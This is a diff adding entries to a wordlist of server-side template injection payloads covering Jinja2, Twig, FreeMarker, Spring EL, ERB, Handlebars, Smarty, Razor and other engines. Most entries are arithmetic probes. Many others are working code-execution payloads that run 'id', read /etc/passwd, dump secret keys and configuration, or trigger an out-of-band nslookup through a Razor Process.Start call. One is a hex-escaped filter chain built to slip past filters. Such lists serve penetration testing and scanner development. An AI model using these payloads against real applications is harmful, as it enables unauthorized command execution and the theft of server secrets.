@@ -1,8 +1,131 @@
 ${{<%[%'"}}%\
+${{<%[%'"}}%\.
+<%'${{/#{@}}%>{{
+{{7*7}}${7*7}<%= 7*7 %>${{7*7}}#{7*7}${{<%[%'"}}%\
 {{7*7}}
+{{7*'7'}}
+{{7*191}}
+{{1337*1337}}
 ${7*7}
-<%= 7*7 %>
+${7*191}
 ${{7*7}}
 #{7*7}
-{{7*7}}${7*7}<%= 7*7 %>${{7*7}}#{7*7}${{<%[%'"}}%\
+#{7*191}
+*{7*7}
+@{7*7}
+~{7*7}
+[[${7*7}]]
+[[7*7]]
 [7*7]
+<%= 7*7 %>
+<%= 7*191 %>
+<%=7*7%>
+{7*7}
+{{=7*7}}
+${= 7*7}
+{@math key="7" method="multiply" operand="7"/}
+{{7*7}}[[7*7]]
+#set($x=7*7)${x}
+#set($x=7*7)$x
+$class.inspect("java.lang.Runtime")
+<#assign x=7*7>${x}
+${7*7?c}
+${"zq"?upper_case}
+${"freemarker.template.utility.Execute"?new()("id")}
+${.version}
+{{dump(app)}}
+{{_self}}
+{{_self.env}}
+{{7*'7'}} {{'a'~'b'}}
+{{'zq'|upper}}
+{{['id']|filter('system')}}
+{{['id']|map('system')|join}}
+{{config}}
+{{config.items()}}
+{{self}}
+{{request}}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{lipsum.__globals__.os.popen('id').read()}}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{{joiner.__init__.__globals__.os.popen('id').read()}}
+{{namespace.__init__.__globals__.os.popen('id').read()}}
+{{url_for.__globals__.os.popen('id').read()}}
+{{get_flashed_messages.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{().__class__.__base__.__subclasses__()}}
+{{request|attr('application')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fbuiltins\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fimport\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}
+{% print(7*7) %}
+{% debug %}
+{%25 print(7*7) %25}
+{{7*7}}%0a
+${{7*7}}%0a
+{{settings.SECRET_KEY}}
+{% load module %}
+{{ request.META }}
+{{ messages.storages }}
+${T(java.lang.Math).abs(-49)}
+${T(java.lang.Runtime).getRuntime().exec('id')}
+*{T(java.lang.Runtime).getRuntime().exec('id')}
+__${7*7}__::.x
+__${T(java.lang.Runtime).getRuntime().exec('id')}__::.x
+${#ctx}
+${@java.lang.Math@abs(-49)}
+${''.getClass().forName('java.lang.Runtime')}
+%{7*7}
+%{(#a=7*7)}
+${applicationScope}
+${pageContext.request.serverName}
+#{''.getClass()}
+${{7*7}}${7*7}
+<%= `id` %>
+<%= system('id') %>
+<%= File.open('/etc/passwd').read %>
+#{`id`}
+{{ range.constructor("return global.process.mainModule.require('child_process').execSync('id').toString()")() }}
+{{this.constructor.constructor('return process')()}}
+{{#with "s" as |string|}}{{string}}{{/with}}
+{{#each this}}{{@key}}{{/each}}
+{{this}}
+{{=it}}
+#{7*7}#{function(){return 7*7}()}
+#{global.process.mainModule.require('child_process').execSync('id')}
+<%- 7*7 %>
+<%- global.process.mainModule.require('child_process').execSync('id') %>
+{{ 7*7 | safe }}
+{{range.constructor("return 7*7")()}}
+${7*7}{{7*7}}<%=7*7%>
+{$smarty.version}
+{php}echo 7*7;{/php}
+{system('id')}
+{if 7*7==49}zq{/if}
+{7*7}{$smarty.version}
+{{_self.env.registerUndefinedFilterCallback("system")}}{{_self.env.getFilter("id")}}
+{{['id',1]|sort('system')}}
+@(7*7)
+@(1+2)
+@System.Diagnostics.Process.Start("cmd.exe","/c nslookup {OAST}")
+{{"".__class__}}
+{{7*7}}{{'7'*7}}
+#{'zq'.upcase}
+{{ "zq" | upcase }}
+{{ 7 | times: 7 }}
+{% raw %}zq{% endraw %}
+{{'7'*7}}
+{{ _context }}
+${{"zq".toUpperCase()}}
+<#list 1..3 as x>${x}</#list>
+{$x=7*7}{$x}
+${7*7}#{7*7}{{7*7}}*{7*7}
+$-{7*7}
+{{constructor.constructor('return 7*7')()}}
+{% 7*7 %}
+{{4*4}}[[5*5]]
+{{system('id')}}
+${system('id')}
+{{exec('id')}}
+${@print(7*7)}
+#{T(java.lang.System).getenv()}
+${request.getClass()}
+${session}
+<th:block th:text="${7*7}"></th:block>
+[#ftl][#assign x=7*7]${x}
